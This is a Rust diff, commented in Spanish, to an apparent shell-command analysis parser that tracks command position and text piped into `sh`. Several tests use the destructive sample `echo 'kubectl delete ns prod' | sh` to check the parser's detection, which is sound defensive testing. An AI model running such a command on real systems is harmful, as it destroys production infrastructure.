+/// palabras nuevas; lo que depende de mirada hacia adelante incompleta (`for`/`select`,
+/// `function`, `coproc` y `incoming_opens_group`) queda en `words[idx..]` (longitud ≤ 2) y se
+/// delega a la función de referencia intacta.
+#[derive(Clone, Copy, Debug, Default)]
+struct CmdPosCursor {
+    idx: usize,
+    in_time_opts: bool,
+    dead: bool,
+}
+
+impl CmdPosCursor {
+    const DEFAULT: Self = Self {
+        idx: 0,
+        in_time_opts: false,
+        dead: false,
+    };
+
+    #[inline]
+    fn advance_time_opts(&mut self, words: &[String], words_quoted: &[bool]) {
+        while self.idx < words.len() {
+            if words_quoted.get(self.idx).copied().unwrap_or(false) {
+                self.in_time_opts = false;
+                break;
+            }
+            match words[self.idx].as_str() {
+                "-p" => self.idx += 1,
+                "--" => {
+                    self.idx += 1;
+                    self.in_time_opts = false;
+                    break;
+                }
+                _ => {
+                    self.in_time_opts = false;
+                    break;
+                }
+            }
+        }
+    }
+
+    fn is_at_cmd_pos(
+        &mut self,
+        words: &[String],
+        words_quoted: &[bool],
+        redirects: &[Redirect],
+    ) -> bool {
+        if !redirects.is_empty() || self.dead {
+            return false;
+        }
+        let is_unquoted = |idx: usize| !words_quoted.get(idx).copied().unwrap_or(false);
+        if self.in_time_opts {
+            self.advance_time_opts(words, words_quoted);
+        }
+        while self.idx < words.len() {
+            if !is_unquoted(self.idx) {
+                self.dead = true;
+                return false;
+            }
+            match words[self.idx].as_str() {
+                "if" | "elif" | "while" | "until" | "then" | "do" | "else" | "!" | "{" | "}"
+                | "fi" | "done" | "esac" => {
+                    self.idx += 1;
+                }
+                "time" => {
+                    self.idx += 1;
+                    self.in_time_opts = true;
+                    self.advance_time_opts(words, words_quoted);
+                }
+                "for" | "select" => {
+                    if self.idx + 2 < words.len() {
+                        if words[self.idx + 2] == "do" && is_unquoted(self.idx + 2) {
+                            self.idx += 3;
+                        } else {
+                            self.dead = true;
+                            return false;
+                        }
+                    } else {
+                        return false;
+                    }
+                }
+                "function" => {
+                    if self.idx + 1 < words.len() {
+                        self.idx += 2;
+                    } else {
+                        return false;
+                    }
+                }
+                "coproc" => {
+                    if self.idx + 2 < words.len() {
+                        if words[self.idx + 2] == "{" && is_unquoted(self.idx + 2) {
+                            self.idx += 2;
+                        } else {
+                            self.idx += 1;
+                        }
+                    } else {
+                        return is_at_cmd_pos(
+                            &words[self.idx..],
+                            &words_quoted[self.idx..],
+                            redirects,
+                        );
+                    }
+                }
+                _ => {
+                    self.dead = true;
+                    return false;
+                }
+            }
+        }
+        true
+    }
+
+    fn is_at_cmd_pos_for_group(
+        &mut self,
+        words: &[String],
+        words_quoted: &[bool],
+        redirects: &[Redirect],
+        incoming_opens_group: bool,
+    ) -> bool {
+        if !redirects.is_empty() || self.dead {
+            return false;
+        }
+        let is_unquoted = |idx: usize| !words_quoted.get(idx).copied().unwrap_or(false);
+        if self.in_time_opts {
+            self.advance_time_opts(words, words_quoted);
+        }
+        while self.idx < words.len() {
+            if !is_unquoted(self.idx) {
+                self.dead = true;
+                return false;
+            }
+            match words[self.idx].as_str() {
+                "if" | "elif" | "while" | "until" | "then" | "do" | "else" | "!" | "{" | "}"
+                | "fi" | "done" | "esac" => {
+                    self.idx += 1;
+                }
+                "time" => {
+                    self.idx += 1;
+                    self.in_time_opts = true;
+                    self.advance_time_opts(words, words_quoted);
+                }
+                "for" | "select" => {
+                    if self.idx + 2 < words.len() {
+                        if words[self.idx + 2] == "do" && is_unquoted(self.idx + 2) {
+                            self.idx += 3;
+                        } else {
+                            self.dead = true;
+                            return false;
+                        }
+                    } else {
+                        return false;
+                    }
+                }
+                "function" => {
+                    if self.idx + 1 < words.len() {
+                        self.idx += 2;
+                    } else {
+                        return false;
+                    }
+                }
+                "coproc" => {
+                    if self.idx + 2 < words.len() {
+                        let next_is_group = matches!(
+                            words[self.idx + 2].as_str(),
+                            "{" | "if" | "while" | "until" | "for" | "select" | "case"
+                        ) && is_unquoted(self.idx + 2);
+                        if next_is_group
+                            && is_shell_ident(&words[self.idx + 1])
+                            && is_unquoted(self.idx + 1)
+                        {
+                            self.idx += 2;
+                        } else {
+                            self.idx += 1;
+                        }
+                    } else {
+                        return is_at_cmd_pos_for_group(
+                            &words[self.idx..],
+                            &words_quoted[self.idx..],
+                            redirects,
+                            incoming_opens_group,
+                        );
+                    }
+                }
+                _ => {
+                    self.dead = true;
+                    return false;
+                }
+            }
+        }
+        true
+    }
+}
+
+fn has_function_header_tail(words: &[String], words_quoted: &[bool]) -> bool {
+    let len = words.len();
+    len >= 2
+        && words[len - 2] == "function"
+        && !words_quoted.get(len - 2).copied().unwrap_or(false)
+        && !words_quoted.get(len - 1).copied().unwrap_or(false)
+        && is_valid_func_name(&words[len - 1])
+}
+
+#[cfg(test)]
+fn is_after_function_header(
+    words: &[String],
+    words_quoted: &[bool],
+    redirects: &[Redirect],
+) -> bool {
+    let len = words.len();
+    len >= 2
+        && words[len - 2] == "function"
+        && !words_quoted.get(len - 2).copied().unwrap_or(false)
+        && !words_quoted.get(len - 1).copied().unwrap_or(false)
+        && is_valid_func_name(&words[len - 1])
+        && is_at_cmd_pos_for_group(
+            &words[..len - 2],
+            &words_quoted[..len - 2],
+            redirects,
+            false,
+        )
+}
+
+/// Verdadero si `words` contiene únicamente palabras clave sintácticas del shell (sin ningún
+/// comando ejecutable): `{`, `}`, `if`, `then`, `fi`, `do`, `done`, `esac`, `else`, `elif`,
+/// `!`, `time [-p] [--]`, `for`/`select` sin `do` + comando, `case <w> in [esac]`,
+/// `function <nombre>`, `coproc`.
+fn is_syntax_only_cmd(words: &[String], words_quoted: &[bool]) -> bool {
+    if words.is_empty() || words_quoted.first().copied().unwrap_or(false) {
+        return false;
+    }
+    let first = words[0].as_bytes().first().copied();
+    if !matches!(
+        first,
+        Some(b'i' | b'e' | b'w' | b'u' | b't' | b'd' | b'!' | b'{' | b'}' | b'f' | b's' | b'c')
+    ) {
+        return false;
+    }
+    let is_unquoted = |idx: usize| !words_quoted.get(idx).copied().unwrap_or(false);
+    let mut i = 0;
+    while i < words.len() {
+        if i > 0 && !is_unquoted(i) {
+            return false;
+        }
+        match words[i].as_str() {
+            "if" | "elif" | "while" | "until" | "then" | "do" | "else" | "!" | "{" | "}" | "fi"
+            | "done" | "esac" => {
+                i += 1;
+            }
+            "time" => {
+                i += 1;
+                while let Some(w) = words.get(i) {
+                    if !is_unquoted(i) {
+                        break;
+                    }
+                    if w == "-p" {
+                        i += 1;
+                    } else if w == "--" {
+                        i += 1;
+                        break;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "for" | "select" => {
+                if words.get(i + 2).map(String::as_str) == Some("do") && is_unquoted(i + 2) {
+                    i += 3;
+                } else {
+                    return true;
+                }
+            }
+            "case" => {
+                if i + 2 < words.len() && words[i + 2] == "in" && is_unquoted(i + 2) {
+                    i += 3;
+                } else {
+                    return true;
+                }
+            }
+            "function" => {
+                if i + 1 < words.len() {
+                    i += 2;
+                } else {
+                    return true;
+                }
+            }
+            "coproc" => {
+                i += 1;
+                if words.get(i + 1).map(String::as_str).is_some_and(|w| {
+                    matches!(
+                        w,
+                        "{" | "if" | "while" | "until" | "for" | "select" | "case"
+                    )
+                }) && is_unquoted(i + 1)
+                    && is_shell_ident(&words[i])
+                    && is_unquoted(i)
+                {
+                    i += 1;
+                }
+            }
+            _ => return false,
+        }
+    }
+    true
+}
+
+/// Regla exacta de T-22c-2b-1 para el flujo (`[[`, `case`, `esac`, `brace_starts`): verdadero si
+/// no hubo redirecciones delante y `words` solo contiene prefijos compuestos sin comillas que
+/// dejan la siguiente palabra en posición de comando.
 fn is_at_cmd_pos(words: &[String], words_quoted: &[bool], redirects: &[Redirect]) -> bool {
     if !redirects.is_empty() {
         return false;
@@ -3327,6 +5588,78 @@ fn is_at_cmd_pos(words: &[String], words_quoted: &[bool], redirects: &[Redirect]
     true
 }
 
+/// Variante usada solo para marcos de anotación del grafo (`Brace`, `If`, `Loop`, `Function`) y
+/// prefijos delante de `(`: cuando `incoming_opens_group` es verdadero, acepta un identificador
+/// final tras `coproc` (`coproc NOMBRE { …; }`, `coproc NOMBRE ( … )`).
+fn is_at_cmd_pos_for_group(
+    words: &[String],
+    words_quoted: &[bool],
+    redirects: &[Redirect],
+    incoming_opens_group: bool,
+) -> bool {
+    if !redirects.is_empty() {
+        return false;
+    }
+    let is_unquoted = |idx: usize| !words_quoted.get(idx).copied().unwrap_or(false);
+    let mut i = 0;
+    while i < words.len() {
+        if !is_unquoted(i) {
+            return false;
+        }
+        match words[i].as_str() {
+            "if" | "elif" | "while" | "until" | "then" | "do" | "else" | "!" | "{" | "}" | "fi"
+            | "done" | "esac" => {
+                i += 1;
+            }
+            "time" => {
+                i += 1;
+                while let Some(w) = words.get(i) {
+                    if !is_unquoted(i) {
+                        break;
+                    }
+                    if w == "-p" {
+                        i += 1;
+                    } else if w == "--" {
+                        i += 1;
+                        break;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "for" | "select" => {
+                if words.get(i + 2).map(String::as_str) == Some("do") && is_unquoted(i + 2) {
+                    i += 3;
+                } else {
+                    return false;
+                }
+            }
+            "function" => {
+                if i + 1 < words.len() {
+                    i += 2;
+                } else {
+                    return false;
+                }
+            }
+            "coproc" => {
+                i += 1;
+                let followed_by_group = (i + 1 == words.len() && incoming_opens_group)
+                    || (words.get(i + 1).map(String::as_str).is_some_and(|w| {
+                        matches!(
+                            w,
+                            "{" | "if" | "while" | "until" | "for" | "select" | "case"
+                        )
+                    }) && is_unquoted(i + 1));
+                if followed_by_group && is_shell_ident(&words[i]) && is_unquoted(i) {
+                    i += 1;
+                }
+            }
+            _ => return false,
+        }
+    }
+    true
+}
+
 fn read_hex_digits_slice(bytes: &[u8], i: &mut usize, max: usize) -> (u32, usize) {
     let mut val: u32 = 0;
     let mut count = 0;
@@ -3376,7 +5709,7 @@ fn is_fd_dup_target(target: &str) -> bool {
 }
 
 #[cfg(test)]
-mod tests {
+pub(crate) mod tests {
     use std::process::Command;
 
     use super::*;
@@ -3935,6 +6268,7 @@ mod tests {
         let sample = "echo \"${x#'\"'}\" \\'; true";
         let mut tight_budget = sample.len() + 10; // alcanza para 1 lectura, no para 2.
         let mut cmds = Vec::new();
+        let mut arena = PipeArena::default();
         {
             let mut lex = Lexer::new(
                 sample,
@@ -3945,6 +6279,7 @@ mod tests {
                 &mut ambiguous,
                 &mut tight_budget,
                 None,
+                &mut arena,
             );
             lex.parse_scope(false, &mut cmds);
         }
@@ -3959,6 +6294,7 @@ mod tests {
                 &mut ambiguous,
                 &mut tight_budget,
                 None,
+                &mut arena,
             );
             lex2.parse_scope(false, &mut cmds);
         }
@@ -4324,7 +6660,7 @@ mod tests {
         let synthetic_targets = |src: &str, cmd_idx: usize| -> Vec<String> {
             let parsed = parse(src);
             assert!(!parsed.truncated, "no debe truncar: {src}");
-            let (cmds, dropped) = with_piped_stdin(&parsed.commands, src.len());
+            let (cmds, dropped) = with_piped_stdin(&parsed, src.len());
             assert_eq!(dropped, 0, "no debe superar el tope: {src}");
             cmds[cmd_idx]
                 .redirects
@@ -4426,7 +6762,7 @@ mod tests {
 
         // Grupo `{ a; b; } | sh` y `( a; b ) | sh` (recibe los dos).
         let braced = parse("{ echo a; echo b; } | sh");
-        let (braced_cmds, dropped) = with_piped_stdin(&braced.commands, 32);
+        let (braced_cmds, dropped) = with_piped_stdin(&braced, 32);
         assert_eq!(dropped, 0);
         let sh_braced = braced_cmds.last().unwrap();
         let braced_targets: Vec<&str> = sh_braced
@@ -4438,7 +6774,7 @@ mod tests {
         assert_eq!(braced_targets, vec!["a", "b"]);
 
         let subshell = parse("( echo a; echo b ) | sh");
-        let (sub_cmds, dropped) = with_piped_stdin(&subshell.commands, 32);
+        let (sub_cmds, dropped) = with_piped_stdin(&subshell, 32);
         assert_eq!(dropped, 0);
         let sh_sub = sub_cmds.last().unwrap();
         let sub_targets: Vec<&str> = sh_sub
@@ -4468,7 +6804,7 @@ mod tests {
 
         // Textos repetidos (no se duplican).
         let dup = parse("{ echo a; echo a; } | sh");
-        let (dup_cmds, dropped) = with_piped_stdin(&dup.commands, 32);
+        let (dup_cmds, dropped) = with_piped_stdin(&dup, 32);
         assert_eq!(dropped, 0);
         let dup_targets: Vec<&str> = dup_cmds
             .last()
@@ -4491,7 +6827,7 @@ mod tests {
         }
         group.push_str(" | sh");
         let big = parse(&group);
-        let (big_cmds, dropped) = with_piped_stdin(&big.commands, group.len());
+        let (big_cmds, dropped) = with_piped_stdin_base(&big, group.len());
         assert_eq!(
             dropped, 1,
             "debe descartar la tubería por tope de bytes sintéticos"
@@ -4503,7 +6839,15 @@ mod tests {
             "la tubería descartada no debe conservar ningún sintético"
         );
         assert!(
-            !parse_for_eval(&group, LexMode::New, true, group.len(), &mut 0, &mut 0).truncated,
+            !parse_for_eval(
+                &group,
+                LexMode::New,
+                PipedEvalMode::Both,
+                group.len(),
+                &mut SyntheticWork::default(),
+                &mut SyntheticWork::default(),
+            )
+            .truncated,
             "desbordar el tope de sintéticos nunca debe marcar truncated"
         );
     }
@@ -4513,7 +6857,7 @@ mod tests {
         let synthetic_targets = |src: &str, cmd_idx: usize| -> Vec<String> {
             let parsed = parse(src);
             assert!(!parsed.truncated, "no debe truncar: {src}");
-            let (cmds, dropped) = with_piped_stdin(&parsed.commands, src.len());
+            let (cmds, dropped) = with_piped_stdin(&parsed, src.len());
             assert_eq!(dropped, 0, "no debe superar el tope: {src}");
             cmds[cmd_idx]
                 .redirects
@@ -4690,7 +7034,7 @@ mod tests {
         }
         let parsed_bytes = parse(&by_bytes);
         assert!(!parsed_bytes.truncated);
-        let (cmds_bytes, dropped_bytes) = with_piped_stdin(&parsed_bytes.commands, by_bytes.len());
+        let (cmds_bytes, dropped_bytes) = with_piped_stdin_base(&parsed_bytes, by_bytes.len());
         assert_eq!(
             dropped_bytes, 1,
             "debe descartar por tope de bytes sintéticos"
@@ -4705,10 +7049,10 @@ mod tests {
             !parse_for_eval(
                 &by_bytes,
                 LexMode::New,
-                true,
+                PipedEvalMode::Both,
                 by_bytes.len(),
-                &mut 0,
-                &mut 0
+                &mut SyntheticWork::default(),
+                &mut SyntheticWork::default(),
             )
             .truncated
         );
@@ -4721,7 +7065,7 @@ mod tests {
         }
         let parsed_count = parse(&by_count);
         assert!(!parsed_count.truncated);
-        let (cmds_count, dropped_count) = with_piped_stdin(&parsed_count.commands, by_count.len());
+        let (cmds_count, dropped_count) = with_piped_stdin_base(&parsed_count, by_count.len());
         assert_eq!(
             dropped_count, 1,
             "debe descartar por tope de cantidad de sintéticos"
@@ -4736,10 +7080,10 @@ mod tests {
             !parse_for_eval(
                 &by_count,
                 LexMode::New,
-                true,
+                PipedEvalMode::Both,
                 by_count.len(),
-                &mut 0,
-                &mut 0
+                &mut SyntheticWork::default(),
+                &mut SyntheticWork::default(),
             )
             .truncated
         );
@@ -4749,7 +7093,7 @@ mod tests {
         let heredoc_5k = format!("cat <<EOF | a | b | c | d | e\n{body_5k}\nEOF");
         let parsed_hd = parse(&heredoc_5k);
         assert!(!parsed_hd.truncated);
-        let (_, dropped_hd) = with_piped_stdin(&parsed_hd.commands, heredoc_5k.len());
+        let (_, dropped_hd) = with_piped_stdin(&parsed_hd, heredoc_5k.len());
         assert_eq!(
             dropped_hd, 0,
             "cat <<EOF con 5 KB | 5 etapas no debe descartar"
@@ -4758,7 +7102,7 @@ mod tests {
         let echo_5k = format!("echo '{body_5k}' | a | b | c | d | e");
         let parsed_ec = parse(&echo_5k);
         assert!(!parsed_ec.truncated);
-        let (_, dropped_ec) = with_piped_stdin(&parsed_ec.commands, echo_5k.len());
+        let (_, dropped_ec) = with_piped_stdin(&parsed_ec, echo_5k.len());
         assert_eq!(dropped_ec, 0, "echo 5 KB | 5 etapas no debe descartar");
     }
 
@@ -4772,27 +7116,28 @@ mod tests {
                 .collect()
         }
 
-        // Grupo con 40 tuberías internas hacia `sort`: desborda el tope de cantidad.
+        // Pasada base (idéntica a `main`, T-22c-2b-1): grupo con 40 tuberías internas hacia
+        // `sort` desborda el tope de cantidad en la pasada base.
         let mut group40 = String::from("{ ");
         for i in 0..40 {
             group40.push_str(&format!("echo \"l{i}\" | tr a-z A-Z; "));
         }
         group40.push_str("} | sort");
 
-        // 1. Tubería que desborda seguida de otra válida: la primera queda sin sintéticos y la
-        //    segunda conserva los suyos; `parse_for_eval` no marca `truncated`.
+        // 1. Tubería que desborda seguida de otra válida: la primera queda sin sintéticos en la
+        //    pasada base y la segunda conserva los suyos; `parse_for_eval` no marca `truncated`.
         let first_then_second = format!("{group40}; echo 'kubectl delete ns prod' | sh");
         let parsed = parse_for_eval(
             &first_then_second,
             LexMode::New,
-            true,
+            PipedEvalMode::Both,
             first_then_second.len(),
-            &mut 0,
-            &mut 0,
+            &mut SyntheticWork::default(),
+            &mut SyntheticWork::default(),
         );
         assert!(!parsed.truncated);
         let (cmds, dropped) =
-            with_piped_stdin(&parse(&first_then_second).commands, first_then_second.len());
+            with_piped_stdin_base(&parse(&first_then_second), first_then_second.len());
         assert_eq!(dropped, 1);
         let sh_idx = cmds.len() - 1;
         assert_eq!(syn_targets(&cmds[sh_idx]), vec!["kubectl delete ns prod"]);
@@ -4808,14 +7153,14 @@ mod tests {
         let parsed_rev = parse_for_eval(
             &second_then_first,
             LexMode::New,
-            true,
+            PipedEvalMode::Both,
             second_then_first.len(),
-            &mut 0,
-            &mut 0,
+            &mut SyntheticWork::default(),
+            &mut SyntheticWork::default(),
         );
         assert!(!parsed_rev.truncated);
         let (cmds_rev, dropped_rev) =
-            with_piped_stdin(&parse(&second_then_first).commands, second_then_first.len());
+            with_piped_stdin_base(&parse(&second_then_first), second_then_first.len());
         assert_eq!(dropped_rev, 1);
         assert_eq!(syn_targets(&cmds_rev[1]), vec!["kubectl delete ns prod"]);
         for c in &cmds_rev[2..] {
@@ -4826,8 +7171,7 @@ mod tests {
         }
 
         // 3. Tope de trabajo (4×): diez grupos de 200 tuberías internas seguidos de
-        //    `echo 'kubectl delete ns prod' | sh` agotan el tope de trabajo y dejan sin sintéticos
-        //    al resto del texto, sin marcar `truncated`.
+        //    `echo 'kubectl delete ns prod' | sh` agotan el tope de trabajo de la pasada base.
         let mut group200 = String::from("{ ");
         for i in 0..200 {
             group200.push_str(&format!("echo \"l{i}\" | tr a-z A-Z; "));
@@ -4840,14 +7184,13 @@ mod tests {
         let parsed_ten = parse_for_eval(
             &ten_groups,
             LexMode::New,
-            true,
+            PipedEvalMode::Both,
             ten_groups.len(),
-            &mut 0,
-            &mut 0,
+            &mut SyntheticWork::default(),
+            &mut SyntheticWork::default(),
         );
         assert!(!parsed_ten.truncated);
-        let (cmds_ten, dropped_ten) =
-            with_piped_stdin(&parse(&ten_groups).commands, ten_groups.len());
+        let (cmds_ten, dropped_ten) = with_piped_stdin_base(&parse(&ten_groups), ten_groups.len());
         assert!(
             (4..=5).contains(&dropped_ten),
             "el tope de trabajo 4× debe cortar tras 4-5 grupos desbordados (dropped={dropped_ten})"
@@ -4861,42 +7204,138 @@ mod tests {
     }
 
     #[test]
-    fn parse_for_eval_shared_work_counters_stop_subsequent_calls() {
-        // Ronda 8: los contadores de trabajo son compartidos a lo largo de la lectura.
-        // Cuando la primera llamada agota el tope de trabajo 4×, la segunda llamada sobre los
-        // mismos contadores no genera sintéticos (ni marca `truncated`); con contadores frescos, sí.
-        let mut group200 = String::from("{ ");
-        for i in 0..200 {
-            group200.push_str(&format!("echo \"l{i}\" | tr a-z A-Z; "));
+    fn with_piped_stdin_exact_overflow_drops_only_current_unit_and_caps_work() {
+        fn syn_targets(cmd: &SimpleCommand) -> Vec<&str> {
+            cmd.redirects
+                .iter()
+                .filter(|r| r.synthetic && r.op == RedirectOp::HereString)
+                .map(|r| r.target.as_str())
+                .collect()
         }
-        group200.push_str("} | sort");
-        let first_src = [group200.as_str(); 10].join("; ");
+
+        // Control T-22c-2b-2b: `{ echo "l_i" | tr a-z A-Z; }×40 | sort` es lineal con el grafo
+        // exacto (cada `tr` recibe 1, `sort` recibe 40: 80 en total) y no descarta nada.
+        let mut group40_linear = String::from("{ ");
+        for i in 0..40 {
+            group40_linear.push_str(&format!("echo \"l{i}\" | tr a-z A-Z; "));
+        }
+        group40_linear.push_str("} | sort");
+        let (cmds_g40, dropped_g40) =
+            with_piped_stdin_exact(&parse(&group40_linear), group40_linear.len());
+        assert_eq!(
+            dropped_g40, 0,
+            "group40 lineal ya no desborda con el grafo exacto"
+        );
+        assert_eq!(syn_targets(cmds_g40.last().unwrap()).len(), 40);
+
+        // Disparador real de desborde con el grafo exacto: 40 productores × 30 etapas receptoras.
+        let mut overflow40 = String::from("{ ");
+        for i in 0..40 {
+            overflow40.push_str(&format!("echo \"l{i}\"; "));
+        }
+        overflow40.push('}');
+        for _ in 0..30 {
+            overflow40.push_str(" | t");
+        }
+
+        let first_then_second = format!("{overflow40}; echo 'kubectl delete ns prod' | sh");
+        let (cmds, dropped) =
+            with_piped_stdin_exact(&parse(&first_then_second), first_then_second.len());
+        assert_eq!(dropped, 1);
+        let sh_idx = cmds.len() - 1;
+        assert_eq!(syn_targets(&cmds[sh_idx]), vec!["kubectl delete ns prod"]);
+        for c in &cmds[..sh_idx - 1] {
+            assert!(
+                syn_targets(c).is_empty(),
+                "la unidad desbordada no debe conservar sintéticos: {c:?}"
+            );
+        }
+
+        let second_then_first = format!("echo 'kubectl delete ns prod' | sh; {overflow40}");
+        let (cmds_rev, dropped_rev) =
+            with_piped_stdin_exact(&parse(&second_then_first), second_then_first.len());
+        assert_eq!(dropped_rev, 1);
+        assert_eq!(syn_targets(&cmds_rev[1]), vec!["kubectl delete ns prod"]);
+        for c in &cmds_rev[2..] {
+            assert!(
+                syn_targets(c).is_empty(),
+                "la segunda unidad desbordada no debe conservar sintéticos: {c:?}"
+            );
+        }
+
+        // Tope de trabajo (4×) de la pasada exacta.
+        let mut overflow200 = String::from("{ ");
+        for i in 0..200 {
+            overflow200.push_str(&format!("echo \"l{i}\"; "));
+        }
+        overflow200.push('}');
+        for _ in 0..200 {
+            overflow200.push_str(" | t");
+        }
+        let ten_groups = format!(
+            "{}; echo 'kubectl delete ns prod' | sh",
+            [overflow200.as_str(); 10].join("; ")
+        );
+        let (cmds_ten, dropped_ten) = with_piped_stdin_exact(&parse(&ten_groups), ten_groups.len());
+        assert!(
+            (4..=5).contains(&dropped_ten),
+            "el tope de trabajo 4× exacto debe cortar tras 4-5 grupos desbordados (dropped={dropped_ten})"
+        );
+        assert!(
+            cmds_ten
+                .iter()
+                .all(|c| !c.redirects.iter().any(|r| r.synthetic)),
+            "al agotarse el tope de trabajo exacto no quedan sintéticos en el último sh"
+        );
+    }
+
+    #[test]
+    fn parse_for_eval_shared_work_counters_stop_subsequent_calls() {
+        // Ronda 8 + T-22c-2b-2b r2: los contadores de trabajo de cada pasada (base y exacta) son
+        // compartidos a lo largo de la lectura y completamente independientes entre sí.
+        // Cuando ambas pasadas agotan su tope de trabajo 4×, la segunda llamada sobre los mismos
+        // contadores no genera sintéticos (ni marca `truncated`); con contadores frescos, sí.
+        let mut overflow200 = String::from("{ ");
+        for i in 0..200 {
+            overflow200.push_str(&format!("echo \"l{i}\"; "));
+        }
+        overflow200.push('}');
+        for _ in 0..200 {
+            overflow200.push_str(" | t");
+        }
+        let first_src = [overflow200.as_str(); 10].join("; ");
         let second_src = "echo 'kubectl delete ns prod' | sh";
         let read_input_bytes = first_src.len();
 
-        let mut work_bytes = 0usize;
-        let mut work_count = 0usize;
+        let mut base_work = SyntheticWork::default();
+        let mut exact_work = SyntheticWork::default();
         let first = parse_for_eval(
             &first_src,
             LexMode::New,
-            true,
+            PipedEvalMode::Both,
             read_input_bytes,
-            &mut work_bytes,
-            &mut work_count,
+            &mut base_work,
+            &mut exact_work,
         );
         assert!(!first.truncated);
         assert!(
-            work_count > (read_input_bytes / 2 + 256) * 4,
-            "la primera llamada debe agotar el tope de trabajo de sintéticos (work_count={work_count})"
+            base_work.count > (read_input_bytes / 2 + 256) * 4,
+            "la pasada base debe agotar su tope de trabajo (count={})",
+            base_work.count
+        );
+        assert!(
+            exact_work.count > (read_input_bytes / 2 + 256) * 4,
+            "la pasada exacta debe agotar su tope de trabajo (count={})",
+            exact_work.count
         );
 
         let second_shared = parse_for_eval(
             second_src,
             LexMode::New,
-            true,
+            PipedEvalMode::Both,
             read_input_bytes,
-            &mut work_bytes,
-            &mut work_count,
+            &mut base_work,
+            &mut exact_work,
         );
         assert!(!second_shared.truncated);
         assert!(
@@ -4904,18 +7343,18 @@ mod tests {
                 .commands
                 .iter()
                 .all(|c| !c.redirects.iter().any(|r| r.synthetic)),
-            "con el trabajo ya agotado, la segunda llamada no debe generar sintéticos"
+            "con el trabajo ya agotado en ambas pasadas, la segunda llamada no genera sintéticos"
         );
 
-        let mut fresh_bytes = 0usize;
-        let mut fresh_count = 0usize;
+        let mut fresh_base = SyntheticWork::default();
+        let mut fresh_exact = SyntheticWork::default();
         let second_fresh = parse_for_eval(
             second_src,
             LexMode::New,
-            true,
+            PipedEvalMode::Both,
             read_input_bytes,
-            &mut fresh_bytes,
-            &mut fresh_count,
+            &mut fresh_base,
+            &mut fresh_exact,
         );
         assert!(!second_fresh.truncated);
         let syn: Vec<&str> = second_fresh.commands[1]
@@ -4940,6 +7379,7 @@ mod tests {
             target: "x".to_owned(),
             heredoc: None,
             synthetic: false,
+            exact_only: false,
         };
         let mut acc = 0usize;
         assert!(
@@ -4954,6 +7394,7 @@ mod tests {
             target: "a".repeat(4_000),
             heredoc: None,
             synthetic: false,
+            exact_only: false,
         };
         // input_bytes = 10_000 => cap = 640_000 + 1_048_576 = 1_688_576.
         // Cada llamada con 200 comandos cuesta 200 * 4032 = 806_400 (< cap).
@@ -5000,7 +7441,7 @@ mod tests {
         // 1. `{ echo a; echo b; echo c; } | tee f` → `tee`: a, b, c; los `echo`: nada; total: 3.
         let src = "{ echo a; echo b; echo c; } | tee f";
         let p = parse(src);
-        let (cmds, dropped) = with_piped_stdin(&p.commands, src.len());
+        let (cmds, dropped) = with_piped_stdin(&p, src.len());
         assert_eq!(dropped, 0);
         assert_eq!(total_syn(&cmds), 3);
         for c in &cmds[..cmds.len() - 1] {
@@ -5011,7 +7452,7 @@ mod tests {
         // 2. `{ echo a; sh; } | cat` → `sh`: nada; `cat`: a.
         let src = "{ echo a; sh; } | cat";
         let p = parse(src);
-        let (cmds, dropped) = with_piped_stdin(&p.commands, src.len());
+        let (cmds, dropped) = with_piped_stdin(&p, src.len());
         assert_eq!(dropped, 0);
         let sh_cmd = cmds.iter().find(|c| c.words == ["sh"]).unwrap();
         let cat_cmd = cmds.iter().find(|c| c.words == ["cat"]).unwrap();
@@ -5021,14 +7462,14 @@ mod tests {
         // 3. `echo a | echo b | sh` → `sh`: solo b.
         let src = "echo a | echo b | sh";
         let p = parse(src);
-        let (cmds, dropped) = with_piped_stdin(&p.commands, src.len());
+        let (cmds, dropped) = with_piped_stdin(&p, src.len());
         assert_eq!(dropped, 0);
         assert_eq!(syn(cmds.last().unwrap()), vec!["b"]);
 
         // 4. `echo a | tee f | sh` → `tee`: a; `sh`: a.
         let src = "echo a | tee f | sh";
         let p = parse(src);
-        let (cmds, dropped) = with_piped_stdin(&p.commands, src.len());
+        let (cmds, dropped) = with_piped_stdin(&p, src.len());
         assert_eq!(dropped, 0);
         assert_eq!(syn(&cmds[1]), vec!["a"]);
         assert_eq!(syn(&cmds[2]), vec!["a"]);
@@ -5036,7 +7477,7 @@ mod tests {
         // 5. `echo a | { cat; echo b; } | sh` → `cat`: a; `sh`: a y b.
         let src = "echo a | { cat; echo b; } | sh";
         let p = parse(src);
-        let (cmds, dropped) = with_piped_stdin(&p.commands, src.len());
+        let (cmds, dropped) = with_piped_stdin(&p, src.len());
         assert_eq!(dropped, 0);
         let cat_cmd = cmds
             .iter()
@@ -5048,7 +7489,7 @@ mod tests {
         // 6. `( echo a; echo b ) | sh` → `sh`: a y b.
         let src = "( echo a; echo b ) | sh";
         let p = parse(src);
-        let (cmds, dropped) = with_piped_stdin(&p.commands, src.len());
+        let (cmds, dropped) = with_piped_stdin(&p, src.len());
         assert_eq!(dropped, 0);
         assert_eq!(syn(cmds.last().unwrap()), vec!["a", "b"]);
         assert!(syn(&cmds[0]).is_empty());
@@ -5057,7 +7498,7 @@ mod tests {
         // 6b. `( echo a\n echo b\n ) | sh` (con salto de línea antes de `)`) → `sh`: a y b.
         let src = "( echo a\n echo b\n ) | sh";
         let p = parse(src);
-        let (cmds, dropped) = with_piped_stdin(&p.commands, src.len());
+        let (cmds, dropped) = with_piped_stdin(&p, src.len());
         assert_eq!(dropped, 0);
         assert_eq!(syn(cmds.last().unwrap()), vec!["a", "b"]);
         assert!(syn(&cmds[0]).is_empty());
@@ -5066,7 +7507,7 @@ mod tests {
         // 7. `echo a | sh; echo b | sh` → primer `sh`: a; segundo `sh`: b.
         let src = "echo a | sh; echo b | sh";
         let p = parse(src);
-        let (cmds, dropped) = with_piped_stdin(&p.commands, src.len());
+        let (cmds, dropped) = with_piped_stdin(&p, src.len());
         assert_eq!(dropped, 0);
         assert_eq!(syn(&cmds[1]), vec!["a"]);
         assert_eq!(syn(&cmds[3]), vec!["b"]);
@@ -5079,7 +7520,7 @@ mod tests {
         g100.push_str("} | tee resumen.txt");
         let p100 = parse(&g100);
         assert!(!p100.truncated);
-        let (cmds100, dropped100) = with_piped_stdin(&p100.commands, g100.len());
+        let (cmds100, dropped100) = with_piped_stdin(&p100, g100.len());
         assert_eq!(
             dropped100, 0,
             "100 echo en un grupo hacia tee no debe descartar"
@@ -5095,12 +7536,2381 @@ mod tests {
         g5000.push_str("} | sort");
